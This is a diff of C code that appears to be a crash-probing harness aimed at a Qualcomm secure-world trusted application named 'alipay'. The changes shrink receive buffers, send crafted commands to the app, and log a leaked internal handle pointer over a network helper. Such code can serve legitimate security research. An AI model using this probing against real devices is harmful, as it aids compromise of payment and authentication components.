@@ -4397,7 +4397,7 @@ static void km_probe_cmds(FILE *o)
 static void ifaa_tlv_probe(FILE *o)
 {
     char ln[512];
-    static uint8_t sb[0x200], rb[0x1000];
+    static uint8_t sb[0x200], rb[0x400];
     static const uint32_t cmds[] = { 3, 5, 6, 7 };
     struct QSEECom_handle *h = NULL;
     int sr = QSEECom_start_app(&h, "/firmware/image", "alipay", 0x1000);
@@ -4448,7 +4448,7 @@ out:
 static int ifaa_oracle_h(struct QSEECom_handle *h, FILE *o, const char *tag)
 {
     char ln[256];
-    static uint8_t sb[0x200], rb[0x1000];
+    static uint8_t sb[0x200], rb[0x400];
     memset(sb, 0, sizeof(sb)); memset(rb, 0, sizeof(rb));
     put32(sb, 0, 8); put32(sb, 4, 8);
     errno = 0; send_alarmed = 0; alarm(8);
@@ -4466,7 +4466,7 @@ static void ifaa_crash_send(struct QSEECom_handle *h, FILE *o, const char *tag,
                             uint32_t cmd, uint32_t total, uint32_t T, uint32_t sl)
 {
     char ln[320];
-    static uint8_t sb[0x200], rb[0x1000];
+    static uint8_t sb[0x200], rb[0x400];
     memset(sb, 0, sizeof(sb)); memset(rb, 0, sizeof(rb));
     put32(sb, 0, cmd); put32(sb, 4, total); put32(sb, 20, T);
     errno = 0; send_alarmed = 0; alarm(8);
@@ -4487,6 +4487,9 @@ static void ifaa_crash_probe(FILE *o)
     snprintf(ln, sizeof(ln), "== ifaacr start rc=%d h=%p errno=%d\n", sr, (void *)h, errno);
     fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
     if (sr != 0 || !h) return;
+    snprintf(ln, sizeof(ln), "== ifaacr handle base=%p sb_len=%u\n",
+             *(void **)h, *(uint32_t *)((char *)h + 8));
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
     /* 1. control oracle before any structured request */
     ifaa_oracle_h(h, o, "baseline-100");
     /* 2. does T1 with a short-but-sufficient buffer break the state? */
